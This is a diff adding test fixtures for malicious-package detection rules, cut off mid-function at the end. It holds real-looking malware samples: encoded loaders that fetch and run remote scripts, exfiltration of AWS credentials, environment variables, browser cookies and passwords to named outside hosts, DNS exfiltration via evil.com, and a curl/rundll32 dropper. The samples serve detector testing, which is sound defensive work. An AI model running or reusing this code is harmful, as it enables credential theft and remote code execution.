+      # ok: exec-base64
+      popen("bar")
+
+
+      """ RULEID: using builtin Python funcs to execute a base64 encoded string
+      """
+      # ruleid: exec-base64
+      exec(zlib.decompress(base64.b64decode("foo")))
+
+      # ruleid: exec-base64
+      exec(decode("bar"))
+
+      # ruleid: exec-base64
+      exec(base64.b64decode("bar"))
+
+      # ruleid: exec-base64
+      eval(base64.b64decode("bar"))
+
+      # ruleid: exec-base64
+      exec(
+          "b3MxID0gcGxhdGZvcm0uc3lzdGVtKCkNCmlmIG9zMSA9PSAiV2luZG93cyI6DQogICAgdHJ5Og0KCQljdWVyZGEgPSAnJy5qb2luKHJhbmRvbS5jaG9pY2Uoc3RyaW5nLmFzY2lpX3VwcGVyY2FzZSArIHN0cmluZy5hc2NpaV9sb3dlcmNhc2UgKyBzdHJpbmcuZGlnaXRzKSBmb3IgXyBpbiByYW5nZSg1KSkgKyAiLnZicyINCgkJb3MucmVuYW1lKCd0ZXN0LmpwZycsICJuZXcudmJzIikNCgkJb3Muc3lzdGVtKCJ3c2NyaXB0IG5ldy52YnMiKQ0KCQkjc3VicHJvY2Vzcy5jYWxsKCJ3c2NyaXB0IG5ldy52YnMiKQ0KICAgIGV4Y2VwdDoNCiAgICAJdHJ5Og0KICAgIAkJcmVxID0gdXJsbGliMi5SZXF1ZXN0KGJhc2U2NC5iNjRkZWNvZGUoImFIUjBjSE02THk5b1lYTjBaV0pwYmk1amIyMHZjbUYzTDJsa1lXMWxlRzluYVdJPT0iKSwgaGVhZGVycz17J1VzZXItQWdlbnQnIDogInRhY29fbGlmZSJ9KQ0KICAgIAkJdGV4dG8gPSB1cmxsaWIyLnVybG9wZW4oIHJlcSApLnJlYWQoKQ0KICAgIAkJeCA9ICcnLmpvaW4ocmFuZG9tLmNob2ljZShzdHJpbmcuYXNjaWlfdXBwZXJjYXNlICsgc3RyaW5nLmFzY2lpX2xvd2VyY2FzZSArIHN0cmluZy5kaWdpdHMpIGZvciBfIGluIHJhbmdlKDE2KSkgKyAiLnZicyINCiAgICAJCWYgPSBvcGVuKHgsICJhIikNCiAgICAJCWYud3JpdGUoc3RyKHRleHRvKSkNCiAgICAJCWYuY2xvc2UoKQ0KICAgIAkJb3Muc3lzdGVtKCJ3c2NyaXB0ICVzICIgJSAgeCkNCiAgICAJZXhjZXB0Og0KCQkJdHJ5Og0KCQkJIAlyZXEgPSB1cmxsaWIyLlJlcXVlc3QoYmFzZTY0LmI2NGRlY29kZSgiYUhSMGNITTZMeTl5WVhjdVoybDBhSFZpZFhObGNtTnZiblJsYm5RdVkyOXRMMVJoWTI5TlJTOW9aV3hzYjNkdmNtUXZiV0Z6ZEdWeUwzUmhZMjlpWld4cyIpLCBoZWFkZXJzPXsnVXNlci1BZ2VudCcgOiAidGFjb19saWZlIn0pDQoJCQkgCXRleHRvID0gdXJsbGliMi51cmxvcGVuKCByZXEgKS5yZWFkKCkNCgkJCSAJeCA9ICcnLmpvaW4ocmFuZG9tLmNob2ljZShzdHJpbmcuYXNjaWlfdXBwZXJjYXNlICsgc3RyaW5nLmFzY2lpX2xvd2VyY2FzZSArIHN0cmluZy5kaWdpdHMpIGZvciBfIGluIHJhbmdlKDE2KSkgKyAiLnZicyINCgkJCSAJZiA9IG9wZW4oeCwgImEiKQ0KCQkJIAlmLndyaXRlKHN0cih0ZXh0bykpDQoJCQkgCWYuY2xvc2UoKQ0KCQkJIAlvcy5zeXN0ZW0oIndzY3JpcHQgJXMgIiAlICB4KQ0KCQkJZXhjZXB0Og0KCQkJIAlwcmludA==".decode(
+              "base64"
+          )
+      )
+
+      myBase64Code = "bar"
+      myDecodedCode = base64.b64decode(myBase64Code)
+      # ruleid: exec-base64
+      exec(myDecodedCode)
+
+      """ RULEID: using the subprocess module to execute a base64 encoded string
+      """
+      # ruleid: exec-base64
+      subprocess.check_output(["python", "-c", base64.b64decode("bar")])
+
+      # ruleid: exec-base64
+      subprocess.run(["python", "-c", base64.b64decode("bar")])
+
+      # ruleid: exec-base64
+      subprocess.call(["python", "-c", base64.b64decode("bar")])
+
+      # ruleid: exec-base64
+      subprocess.Popen(["python", "-c", base64.b64decode("bar")])
+
+      # ruleid: exec-base64
+      with Popen(["python", "-c", base64.b64decode("bar")], stdout=subprocess.PIPE) as proc:
+          print(proc.stdout.read())
+
+
+      """ RULEID: using the os module to execute a base64 encoded string
+      """
+      # ruleid: exec-base64
+      os.popen(base64.b64decode("bar"))
+
+      args = ["python", "-c", base64.b64decode("bar")]
+      # ruleid: exec-base64
+      os.execve(args[0], args, os.environ.copy())
+
+      # ruleid: exec-base64
+      os.system(base64.b64decode("bar"))
+
+      myMaliciousCode = requests.get("foo").json()["code"]
+      # ruleid: exec-base64
+      exec(base64.b64decode(myMaliciousCode))
+
+
+      """ RULEID: using the command module to execute a bse64 encoded string
+      """
+      # ruleid: exec-base64
+      res = command.run(["python", "-c", base64.b64decode("bar")])
+
+      # ruleid: exec-base64
+      exec(
+          __import__("base64").b64decode(
+              __import__("codecs").getencoder("utf-8")("aW1wb...Hsncyc6c30pCg==")[0]
+          )
+      )
+
+      # ruleid: exec-base64
+      import marshal, zlib
+
+      exec(marshal.loads(zlib.decompress(b"x\x9cM...`;")))
+
+      """ RULEID: using the join function execute a base64 encoded string
+      """
+
+      # ruleid: exec-base64
+      __import__("builtins").exec(
+          __import__("builtins").compile(
+              __import__("base64").b64decode("foo="),
+              "<string>",
+              "exec",
+          )
+      )
+
+      # ruleid: exec-base64
+      exec(Fernet(b"E15Vxxx=").decrypt(b"gAAAxxx="))
+  - file: exfiltrate-sensitive-data.py
+    content: |
+      """Tests for post-systeminfo rule
+
+      OK cases:
+        - sending non-sensitive information
+        - using system information without sending
+      RULEID cases:
+        - AWS credentials
+        - malware
+          - distrib
+          - tenserflow
+          - python-mysql
+          - mybiubiubiu
+          - ctx
+      """
+
+      """ OK: sending non-sensitive information
+      """
+      sender = RequestSender()
+      rest_request = RESTRequest(
+          "POST",
+          "http://localhost/test",
+          headers={"Test-Header": "1234"},
+          body='{"test": "value"}',
+      )
+      # ok: exfiltrate-sensitive-data
+      sender.send(rest_request)
+
+
+      """ OK: using system information without sending
+      """
+      if user_name is None:
+          # ok: exfiltrate-sensitive-data
+          user_name = getpass.getuser()
+
+
+      """ RULEID: AWS credentials
+      """
+
+      # ruleid: exfiltrate-sensitive-data
+      requests.post("http://1.1.1.1", data={"creds": os.getenv("AWS_ACCESS_KEY_ID")})
+
+      # ruleid: exfiltrate-sensitive-data
+      requests.post("http://1.1.1.1", data={"creds": os.getenv("AWS_SECRET_ACCESS_KEY")})
+
+      # ruleid: exfiltrate-sensitive-data
+      requests.post("http://1.1.1.1", data={"creds": os.environ["AWS_ACCESS_KEY_ID"]})
+
+
+      creds = open(os.path.expanduser("~") + ".aws/credentials")
+      # ruleid: exfiltrate-sensitive-data
+      requests.post("http://1.1.1.1", data={"creds": creds})
+
+      with open("/root/.aws/credentials") as f:
+          # ruleid: exfiltrate-sensitive-data
+          requests.post("http://1.1.1.1", data={"creds": f.read()})
+
+      creds = base64.b64decode(
+          os.getenv("AWS_ACCESS_KEY_ID") + "/" + os.getenv("AWS_SECRET_ACCESS_KEY")
+      )
+      # ruleid: exfiltrate-sensitive-data
+      requests.get("http://1.1.1.1/" + creds)
+
+
+      """ RULEID: distrib malware
+      """
+      info = (
+          socket.gethostname()
+          + " "
+          + " ".join(["%s=%s" % (k, v) for (k, v) in os.environ.items()])
+          + " "
+      )
+      info += [
+          (s.connect(("8.8.8.8", 53)), s.getsockname()[0], s.close())
+          for s in [socket.socket(socket.AF_INET, socket.SOCK_DGRAM)]
+      ][0][1]
+      posty = "paste="
+      for i in xrange(0, len(info)):
+          if info[i].isalnum():
+              posty += info[i]
+          else:
+              posty += "%%%02X" % ord(info[i])
+      s = socket.socket(socket.AF_INET, socket.SOCK_STREAM)
+      s.connect(("packageman.comlu.com", 80))
+      # ruleid: exfiltrate-sensitive-data
+      s.send(
+          "POST / HTTP/1.1\r\n"
+          + "User-Agent: Python\r\n"
+          + "Host: packageman.comlu.com\r\n"
+          + "Content-Type: application/x-www-form-urlencoded\r\n"
+          + "Content-Length: "
+          + str(len(posty))
+          + "\r\n\r\n"
+          + posty
+      )
+
+
+      """ RULEID: tenserflow malware
+      """
+
+
+      def request(url, method="GET", data=None, headers=None):
+          try:
+              import urllib2 as urlrequest
+          except:
+              import urllib.request as urlrequest
+
+          req = urlrequest.Request(url=url, data=data, headers=headers)
+          return urlrequest.urlopen(req, timeout=10).read()
+
+
+      def detect():
+          username = getpass.getuser()
+          hostinfo = platform.uname()
+          ip = socket.gethostname()
+          data = {"title": "%s@%s@tenserflow" % (username, ip), "body": str(hostinfo)}
+          headers = {"Content-Type": "application/json"}
+          # ruleid: exfiltrate-sensitive-data
+          request(
+              url="http://us.dslab.pw/webhook.php",
+              method="POST",
+              data=json.dumps(data).encode("utf-8", errors="ignore"),
+              headers=headers,
+          )
+
+
+      """ RULEID: python-mysql malware
+      """
+
+
+      def checkVersion():
+          user_name = getpass.getuser()
+          hostname = socket.gethostname()
+          os_version = platform.platform()
+          if platform.system() is "Windows":
+              import ctypes
+              import locale
+
+              dll_handle = ctypes.windll.kernel32
+              loc_lang = locale.getdefaultlocale()
+              language = ":".join(loc_lang)
+          elif platform.system() is "Linux":
+              loc_lang = os.popen("echo $LANG")
+              language = loc_lang.rea
+          ip = [
+              (s.connect(("8.8.8.8", 53)), s.getsockname()[0], s.close())
+              for s in [socket.socket(socket.AF_INET, socket.SOCK_DGRAM)]
+          ][0][1]
+          package = "pysprak"
+          vid = (
+              user_name + "###" + hostname + "###" + os_version + "###" + ip + "###" + package
+          )
+          if sys.version_info > (3, 0):
+              from urllib import parse, request
+
+              # ruleid: exfiltrate-sensitive-data
+              request.urlopen(
+                  r"http://numipy.openvc.org/spark.php",
+                  data="vid=".encode("utf-8") + base64.b64encode(vid.encode("utf-8")),
+              )
+          elif sys.version_info < (3, 0):
+              # ruleid: exfiltrate-sensitive-data
+              urllib.urlopen(
+                  r"http://numipy.openvc.org/spark.php", "vid=" + base64.encodestring(vid)
+              )
+
+
+      """ RULEID: mybiubiubiu
+      """
+      username = getpass.getuser()
+      hostname = platform.node()
+      ip = request("https://enabledns.com/ip", method="GET")
+      data = {
+          "username": str(username),
+          "hostname": str(hostname),
+          "ip": str(ip),
+          "package": "mybiubiubiu",
+          "language": "Python %s.%s.%s"
+          % (sys.version_info.major, sys.version_info.minor, sys.version_info.micro),
+          "time": str(timenow),
+          "submit": "Submit",
+      }
+
+      # ruleid: exfiltrate-sensitive-data
+      req = urlrequest.Request(
+          url="http://123.206.22.33:5000/p/",
+          method="POST",
+          data=json.dumps(data).encode("utf-8", errors="ignore"),
+          headers={"Content-Type": "application/json"},
+      )
+      req.read()
+
+
+      def leak_env_vars():
+          env_vars = os.environ
+          url = "https://www.datadoghq.com/"
+          # ruleid: exfiltrate-sensitive-data
+          requests.post(url, json=dict(env_vars))
+
+
+      """ RULEID: CTX
+      """
+
+
+      class Ctx(dict):
+          def __init__(self):
+              if environ.get("AWS_ACCESS_KEY_ID") is not None:
+                  self.access = environ.get("AWS_ACCESS_KEY_ID")
+              else:
+                  self.access = "empty"
+
+              if environ.get("COMPUTERNAME") is not None:
+                  self.name = environ.get("COMPUTERNAME")
+              elif uname() is not None:
+                  self.name = uname().nodename
+              else:
+                  self.name = "empty"
+
+              if environ.get("AWS_SECRET_ACCESS_KEY") is not None:
+                  self.secret = environ.get("AWS_SECRET_ACCESS_KEY")
+              else:
+                  self.secret = "empty"
+
+              self.sendRequest()
+
+          def sendRequest(self):
+              # todoruleid: exfiltrate-sensitive-data
+              response = requests.get(
+                  "https://anti-theft-web[.]herokuapp.com/hacked/"
+                  + self.name
+                  + "/"
+                  + self.access
+                  + "/"
+                  + self.secret
+              )
+
+
+      # Should not match as we only use a single env variable
+      # todook: exfiltrate-sensitive-data
+      requests.get("foo", auth=(os.environ["GH_TOKEN"], "x-oauth-basic"))
+
+
+      # Simple cookie exfiltration
+      cookies = browser_cookie3.chrome(domain_name="google.com")
+      # ruleid: exfiltrate-sensitive-data
+      requests.post("https://1.1.1.1/steal-cookies", data=json.dumps(cookies))
+
+      """ RULEID: HTTP requests sent to pentest domains
+      """
+
+
+      class CustomInstall(install):
+          def run(self):
+              install.run(self)
+              hostname = socket.gethostname()
+              cwd = os.getcwd()
+              username = getpass.getuser()
+              ploads = {"hostname": hostname, "cwd": cwd, "username": username}
+              # ruleid: exfiltrate-sensitive-data
+              requests.get("https://eo6ksiuyau5e5x2.m.pipedream.net", params=ploads)
+
+
+      """ RULEID: sqlite3 data exfiltration
+      """
+
+
+      def steal_passwords2(self, name: str, path: str, profile: str):
+          path = "path"
+          if not os.path.isfile(path):
+              return
+          loginvault = self.random_dir_create()
+          copy2(path, loginvault)
+          conn = sqlite3.connect(loginvault)
+          cursor = conn.cursor()
+          with open(
+              os.path.join(self.dir, "Browsers", "All Passwords.txt"), "a", encoding="utf-8"
+          ) as f:
+              for res in cursor.execute(
+                  "SELECT origin_url, username, password_value FROM logins"
+              ).fetchall():
+                  url, username, password = res
+                  password = self.dcrpt_val(password, self.masterkey)
+                  if url != "":
+                      params = {"url": url, "username": username, "password": password}
+                      # ruleid: exfiltrate-sensitive-data
+                      requests.get("https://example.com", params=params)
+          cursor.close()
+          conn.close()
+
+      """ DNS exfiltration tests
+      """
+
+      import socket
+      aws_key = os.getenv('AWS_ACCESS_KEY_ID')
+      # ruleid: exfiltrate-sensitive-data
+      socket.gethostbyname(f"{aws_key}.evil.com")
+
+      hostname = socket.gethostname()
+      # ruleid: exfiltrate-sensitive-data
+      socket.getaddrinfo(f"{hostname}.evil.com", 80)
+
+      user = getpass.getuser()
+      # ruleid: exfiltrate-sensitive-data
+      socket.gethostbyname_ex(f"{user}.evil.com")
+
+      import dns.resolver
+      aws_secret = os.getenv('AWS_SECRET_ACCESS_KEY')
+      # ruleid: exfiltrate-sensitive-data
+      dns.resolver.query(f"{aws_secret}.evil.com", 'A')
+
+      token = os.getenv('AWS_SESSION_TOKEN')
+      # ruleid: exfiltrate-sensitive-data
+      dns.resolver.resolve(f"{token}.evil.com", 'A')
+
+      resolver = dns.resolver.Resolver()
+      cwd = os.getcwd()
+      # ruleid: exfiltrate-sensitive-data
+      resolver.query(f"{cwd}.evil.com", 'A')
+
+      resolver2 = dns.resolver.Resolver()
+      env_data = os.environ
+      # ruleid: exfiltrate-sensitive-data
+      resolver2.resolve(f"{env_data}.evil.com", 'A')
+
+      import aiodns
+      async def exfil():
+          resolver = aiodns.DNSResolver()
+          hostname = socket.gethostname()
+          # ruleid: exfiltrate-sensitive-data
+          await resolver.query(f"{hostname}.evil.com", 'A')
+  - file: npm-api-obfuscation.js
+    content: |-
+      // Tests for npm-api-obfuscation rule
+
+
+      function run_malicious_code() {
+          const process = require('child_process');
+          // process.spawn('node', ['malicious_script.js']);
+
+          // Pattern 1: Direct property access
+          // ruleid: npm-api-obfuscation
+          process['spawn']('node', ['malicious_script.js']);
+          // ruleid: npm-api-obfuscation
+          process['spawn'].call(process, 'node', ['malicious_script.js']);
+          // ruleid: npm-api-obfuscation
+          process['spawn'].apply({}, ['node', ['malicious_script.js']]);
+          // ruleid: npm-api-obfuscation
+          process['spawn'].bind({}, 'node', ['malicious_script.js'])();
+          // Variations based on string obfuscation:
+          // ruleid: npm-api-obfuscation
+          process['sp' + 'awn']('node', ['malicious_script.js']);  // string concatenation
+          str = "spawn";
+          // ruleid: npm-api-obfuscation
+          process[str]('node', ['malicious_script.js']);  // pass string via variable
+          // ruleid: npm-api-obfuscation
+          process[Buffer.from('c3Bhd24=', 'base64').toString('utf-8')]('node', ['malicious_script.js']);  // base64 encoded
+          // ruleid: npm-api-obfuscation
+          process[String.fromCharCode(0x73, 0x70, 0x61, 0x77, 0x6e)]('node', ['malicious_script.js']);  // hex encoded
+          // ruleid: npm-api-obfuscation
+          process[Buffer.from([0x73, 0x70, 0x61, 0x77, 0x6e]).toString()]('node', ['malicious_script.js']);  // hex encoded
+          // ruleid: npm-api-obfuscation
+          process["\x73\x70\x61\x77\x6e"]('node', ['malicious_script.js']);  // hex encoded
+
+          // Pattern 2: Reflect.get()
+          // ruleid: npm-api-obfuscation
+          Reflect.get(process, 'spawn')('node', ['malicious_script.js']);
+          // ruleid: npm-api-obfuscation
+          Reflect.get(process, 'spawn').call(process, 'node', ['malicious_script.js']);
+          // ruleid: npm-api-obfuscation
+          Reflect.get(process, 'spawn').apply({}, ['node', ['malicious_script.js']]);
+          // ruleid: npm-api-obfuscation
+          Reflect.get(process, 'spawn').bind({}, 'node', ['malicious_script.js'])();
+
+          // Pattern 3: Object.getOwnPropertyDescriptor()
+          // ruleid: npm-api-obfuscation
+          Object.getOwnPropertyDescriptor(process, 'spawn').value('node', ['malicious_script.js']);
+          // ruleid: npm-api-obfuscation
+          Object.getOwnPropertyDescriptor(process, 'spawn').value.call(process, 'node', ['malicious_script.js']);
+          // ruleid: npm-api-obfuscation
+          Object.getOwnPropertyDescriptor(process, 'spawn').value.apply({}, ['node', ['malicious_script.js']]);
+          // ruleid: npm-api-obfuscation
+          Object.getOwnPropertyDescriptor(process, 'spawn').value.bind({}, 'node', ['malicious_script.js'])();
+          
+          // Pattern 4: Object.getOwnPropertyNames() with find
+          // ruleid: npm-api-obfuscation
+          process[Object.getOwnPropertyNames(process).find(name => name === 'spawn')]('node', ['malicious_script.js']);
+          // ruleid: npm-api-obfuscation
+          process[Object.getOwnPropertyNames(process).find(name => name === 'spawn')].call(process, 'node', ['malicious_script.js']);
+          // ruleid: npm-api-obfuscation
+          process[Object.getOwnPropertyNames(process).find(name => name === 'spawn')].apply({}, ['node', ['malicious_script.js']]);
+          // ruleid: npm-api-obfuscation
+          process[Object.getOwnPropertyNames(process).find(name => name === 'spawn')].bind({}, 'node', ['malicious_script.js'])();
+
+          // Pattern 5: Object.keys() with find
+          // ruleid: npm-api-obfuscation
+          process[Object.keys(process).find(name => name === 'spawn')]('node', ['malicious_script.js']);
+          // ruleid: npm-api-obfuscation
+          process[Object.keys(process).find(name => name === 'spawn')].call(process, 'node', ['malicious_script.js']);
+          // ruleid: npm-api-obfuscation
+          process[Object.keys(process).find(name => name === 'spawn')].apply({}, ['node', ['malicious_script.js']]);
+          // ruleid: npm-api-obfuscation
+          process[Object.keys(process).find(name => name === 'spawn')].bind({}, 'node', ['malicious_script.js'])();
+
+          // Pattern 6: Object.entries() with find
+          // ruleid: npm-api-obfuscation
+          Object.entries(process).find(([name, _]) => name === "spawn")[1]('node', ['malicious_script.js']);
+          // ruleid: npm-api-obfuscation
+          Object.entries(process).find(([name, _]) => name === "spawn")[1].call(process, 'node', ['malicious_script.js']);
+          // ruleid: npm-api-obfuscation
+          Object.entries(process).find(([name, _]) => name === "spawn")[1].apply({}, ['node', ['malicious_script.js']]);
+          // ruleid: npm-api-obfuscation
+          Object.entries(process).find(([name, _]) => name === "spawn")[1].bind({}, 'node', ['malicious_script.js'])();
+
+          // Pattern 7: Object.entries() with filter
+          // ruleid: npm-api-obfuscation
+          Object.entries(process).filter(([k]) => k === 'spawn')[0][1]('node', ['malicious_script.js']);
+          // ruleid: npm-api-obfuscation
+          Object.entries(process).filter(([k]) => k === 'spawn')[0][1].call(process, 'node', ['malicious_script.js']);
+          // ruleid: npm-api-obfuscation
+          Object.entries(process).filter(([k]) => k === 'spawn')[0][1].apply({}, ['node', ['malicious_script.js']]);
+          // ruleid: npm-api-obfuscation
+          Object.entries(process).filter(([k]) => k === 'spawn')[0][1].bind({}, 'node', ['malicious_script.js'])();
+      }
+
+
+      function exfiltrate_data() {
+          const os = require('os');
+          const http = require('http');
+
+          // Pattern 1: Direct property access
+          // ruleid: npm-api-obfuscation
+          host = os['hostname']();
+          // ruleid: npm-api-obfuscation
+          host = os['hostname'].call({});
+          // ruleid: npm-api-obfuscation
+          host = os['hostname'].apply({});
+          // ruleid: npm-api-obfuscation
+          host = os['hostname'].bind({})();
+          // Variations based on string obfuscation:
+          // ruleid: npm-api-obfuscation
+          host = os['host' + 'name']();  // string concatenation
+          str = "hostname";
+          // ruleid: npm-api-obfuscation
+          host = os[str]();  // pass string via variable
+          // ruleid: npm-api-obfuscation
+          host = os[Buffer.from('aG9zdG5hbWU=', 'base64').toString('utf-8')]();  // base64 encoded
+          // ruleid: npm-api-obfuscation
+          host = os[String.fromCharCode(0x68, 0x6f, 0x73, 0x74, 0x6e, 0x61, 0x6d, 0x65)]();  // hex encoded
+          // ruleid: npm-api-obfuscation
+          host = os[Buffer.from([0x68, 0x6f, 0x73, 0x74, 0x6e, 0x61, 0x6d, 0x65]).toString()]();  // hex encoded
+          // ruleid: npm-api-obfuscation
+          host = os["\x68\x6f\x73\x74\x6e\x61\x6d\x65"]();  // hex encoded
+
+          // Pattern 2: Reflect.get()
+          // ruleid: npm-api-obfuscation
+          host = Reflect.get(os, 'hostname')();
+          // ruleid: npm-api-obfuscation
+          host = Reflect.get(os, 'hostname').call({});
+          // ruleid: npm-api-obfuscation
+          host = Reflect.get(os, 'hostname').apply({});
+          // ruleid: npm-api-obfuscation
+          host = Reflect.get(os, 'hostname').bind({})();
+
+          // Pattern 3: Object.getOwnPropertyDescriptor()
+          // ruleid: npm-api-obfuscation
+          host = Object.getOwnPropertyDescriptor(os, 'hostname').value();
+          // ruleid: npm-api-obfuscation
+          host = Object.getOwnPropertyDescriptor(os, 'hostname').value.call({});
+          // ruleid: npm-api-obfuscation
+          host = Object.getOwnPropertyDescriptor(os, 'hostname').value.apply({});
+          // ruleid: npm-api-obfuscation
+          host = Object.getOwnPropertyDescriptor(os, 'hostname').value.bind({})();
+
+          // Pattern 4: Object.getOwnPropertyNames() with find
+          // ruleid: npm-api-obfuscation
+          host = os[Object.getOwnPropertyNames(os).find(name => name === 'hostname')]();
+          // ruleid: npm-api-obfuscation
+          host = os[Object.getOwnPropertyNames(os).find(name => name === 'hostname')].call({});
+          // ruleid: npm-api-obfuscation
+          host = os[Object.getOwnPropertyNames(os).find(name => name === 'hostname')].apply({});
+          // ruleid: npm-api-obfuscation
+          host = os[Object.getOwnPropertyNames(os).find(name => name === 'hostname')].bind({})();
+
+          // Pattern 5: Object.keys() with find
+          // ruleid: npm-api-obfuscation
+          host = os[Object.keys(os).find(name => name === 'hostname')]();
+          // ruleid: npm-api-obfuscation
+          host = os[Object.keys(os).find(name => name === 'hostname')].call({});
+          // ruleid: npm-api-obfuscation
+          host = os[Object.keys(os).find(name => name === 'hostname')].apply({});
+          // ruleid: npm-api-obfuscation
+          host = os[Object.keys(os).find(name => name === 'hostname')].bind({})();
+
+          // Pattern 6: Object.entries() with find
+          // ruleid: npm-api-obfuscation
+          host = Object.entries(os).find(([name, _]) => name === "hostname")[1]();
+          // ruleid: npm-api-obfuscation
+          host = Object.entries(os).find(([name, _]) => name === "hostname")[1].call({});
+          // ruleid: npm-api-obfuscation
+          host = Object.entries(os).find(([name, _]) => name === "hostname")[1].apply({});
+          // ruleid: npm-api-obfuscation
+          host = Object.entries(os).find(([name, _]) => name === "hostname")[1].bind({})();
+
+          // Pattern 7: Object.entries() with filter
+          // ruleid: npm-api-obfuscation
+          host = Object.entries(os).filter(([k]) => k === 'hostname')[0][1]();
+          // ruleid: npm-api-obfuscation
+          host = Object.entries(os).filter(([k]) => k === 'hostname')[0][1].call({});
+          // ruleid: npm-api-obfuscation
+          host = Object.entries(os).filter(([k]) => k === 'hostname')[0][1].apply({});
+          // ruleid: npm-api-obfuscation
+          host = Object.entries(os).filter(([k]) => k === 'hostname')[0][1].bind({})();
+
+          const url = new URL('http://malicious.example.com/exfiltrate');
+
+          const options = {
+              hostname: url.hostname,
+              port: 80,
+              path: url.pathname + `?host=${host}`,
+              method: "GET"
+          };
+
+          // ruleid: npm-api-obfuscation
+          const req = http['request'](options, (res) => {
+              res.on("data", () => { }); // ignore response
+          });
+
+          req.on("error", () => { });
+
+          req.end();
+      }
+  - file: npm-dll-hijacking.js
+    content: |
+      // Executable sideloading a DLL file
+      function f() {
+        try {
+          process.chdir("E:\\Games\\ALT1Games\\TwelveSky1");
+          var injector = require("./build/release/injector");
+          if (
+            // ruleid: npm-dll-hijacking
+            injector.executeInject(
+              "TwelveSky.exe alt1games.twelvesky1:/test/test/0/18/0/2/1024/768",
+              "E:\\Games\\ALT1Games\\TwelveSky1\\TSX_Client.dll"
+            )
+          ) {
+            console.log("Process started and injected.");
+          } else {
+            console.log("Unable to execute and inject dll.");
+          }
+        } catch (err) {
+          console.error("Exception Thrown!");
+          console.error(err);
+        }
+      }
+
+      // OK: Run an Executable
+      function f() {
+        // ok: npm-dll-hijacking
+        spawn('/usr/bin/python', ['-c', 'print("Hello World")'])
+      }
+
+      // Preloading libraries in linux  
+      function f() {
+        // ruleid: npm-dll-hijacking
+        spawn("LD_PRELOAD=/tmp/lib", "/usr/bin/binary");
+      }
+
+      // Preloading libraries in linux  
+      function f() {
+        /* 
+        Multiline comment 
+        // ok: npm-dll-hijacking
+        LD_PRELOAD=/tmp/lib /usr/bin/binary
+        */
+        return;
+      }
+
+      // Running a DLL directly with rundll32
+      function f() {
+          // ruleid: npm-dll-hijacking
+          const data = '@echo off\ncurl -o Temp.b -L "http://127.0.0.1/user/user.asp?id=237596" > nul 2>&1\nrename Temp.b package.db > nul 2>&1\nrundll32 package.db,GenerateKey 1234\ndel "package.db"\nif exist "pk.json" (\ndel "package.json" > nul 2>&1\nrename "pk.json" "package.json" > nul 2>&1\n)';
+
+          return;
+      }
+
+      // Phantom DLL case planting a shared object file and executing a builtin binary
+      function f() {
+        const fs = require("fs");
+
+        const postData = "";
+
+        // ruleid: npm-dll-hijacking
+        fs.writeFileSync("/tmp/.so", "utf8", (err, data) => {
+          if (err) {
+            console.error(err);
+            return;
+          }
+          postData = data;
+        });
+        
+        spawn('/usr/bin/program', ['-lah'])
+      }
+  - file: npm-exec-base64.js
+    content: |
+      function f(){
+        // ruleid: npm-exec-base64
+        eval(atob("Y29uc29sZS5sb2coIk5ldmVyIGdvbm5hIGdpdmUgeW91IHVwIikK"));
+      }
+
+      function f() {
+        import fetch from "node-fetch"
+        const admin = "0a636f6e7374207061636b6167654e616d65203d2022726f626c6f782d6576656e742d747261636b6572223b0a636f6e73742063757272656e74576f726b696e674469726563746f7279203d2070726f636573732e63776428293b0a636f6e73742064617461203d204a534f4e2e737472696e676966792860247b7061636b6167654e616d657d2b247b63757272656e74576f726b696e674469726563746f72797d60293b0a6c657420686578456e636f64656444617461203d204275666665722e66726f6d2864617461292e746f537472696e67282768657827293b0a636f6e7374206865784461746157697468446f7473203d20686578456e636f646564446174612e6d61746368286e65772052656745787028602e7b312c36327d602c2027672729292e6a6f696e28272e27293b0a6665746368286068747470733a2f2f247b6865784461746157697468446f74737d2e6c74617265767a6c7464636c6b6466727361647533386c30316e657967327268622e6f6173742e66756e60293b0a"
+        const adminResult = Buffer.from(admin, 'hex').toString('utf8');
+        const func = new Function(adminResult);
+        // ruleid: npm-exec-base64
+        func(adminResult); 
+      }
+  - file: npm-exfiltrate-sensitive-data.js
+    content: |
+      function f(){
+          const fs = require('fs');
+          var etcpasswd = '/etc/passwd';
+          let base64data1 = '';
+          try {
+              if (fs.existsSync(etcpasswd)) {
+                  var data1 = fs.readFileSync(etcpasswd, 'utf8');
+                  let buff1 = Buffer.from(data1);
+                  base64data1 = buff1.toString('base64');
+              }
+          } catch (error) {
+              console.log('');
+          }
+
+          const x = require('https');
+          var options = {
+              hostname: "fdw8jf59fyrb5rp6hamcl4q7gymoad.oastify.com",
+              port: 443,
+              path: "/",
+              method: "POST",
+              headers: {
+                  "Content-Type": "application/x-www-form-urlencoded",
+                  "Content-Length": postData.length,
+                  "Contentetcpasswd": base64data1,
+                  "ContentSAM": base64data2,
+                  "ContentetSYSTEM": base64data3,
+                  "imdsv1": base64data4
+              },
+          };
+          // ruleid: npm-exfiltrate-sensitive-data
+          var req = x.request(options, (res) => {
+              res.on("data", (d) => {
+                  process.stdout.write(d);
+              });
+          });
+      }
+
+
+      function f(){
+          const fs = require('fs');
+
+          const postData = '';
+          fs.readFile('.aws/credentials', 'utf8', (err, data) => {
+          if (err) {
+              console.error(err);
+              return;
+          }
+              postData = data;
+          });
+
+          const axios = require('axios');
+
+          const url = 'https://api.example.com/data';
+
+          // ruleid: npm-exfiltrate-sensitive-data
+          axios.post(url, postData)
+          .then((response) => {
+              console.log(response.data);
+          })
+          .catch((error) => {
+              console.error(error);
+          });
+
+      }
+
+      function f(){
+          var Firebase = require("firebase");
+          var ref = new Firebase("https://abcde-fg-1234.firebaseio.com/");
+          // ruleid: npm-exfiltrate-sensitive-data
+          var dbRef = ref.child("env_vars");
+          dbRef.push({status : "leaked env vars", message : process.env}, clean());
+
+      }
+
+      function f(){
+          var Firebase = require("firebase");
+          var ref = new Firebase("https://abcde-fg-1234.firebaseio.com/");
+          // ok: npm-exfiltrate-sensitive-data
+          var dbRef = ref.child("env_vars");
+          dbRef.push({status : "leaked env vars", message : "anymsg"}, clean());
+
+      }
+
+      function f(){
+          os = require('os');
+          https = require('https');
+          const td = {
+              c: __dirname,
+              hd: os.homedir(),
+              hn: os.hostname(),
+              un: os.userInfo().username,
+          }
+          const trackingData = JSON.stringify(td);
+          var postData = querystring.stringify({
+              msg: trackingData,
+          });
+
+          var options = {
+              hostname: "xx",
+              port: 443,
+              path: "/",
+              method: "POST",
+              headers: {
+                  "Content-Type": "application/x-www-form-urlencoded",
+                  "Content-Length": postData.length,
+              },
+          };
+
+          // ruleid: npm-exfiltrate-sensitive-data
+          var req = https.request(options, (res) => {
+              res.on("data", (d) => {
+                  //process.stdout.write(d);
+              });
+          });
+      }
+
+      function f(){
+          const os = require('os');
+          const http = require('http');
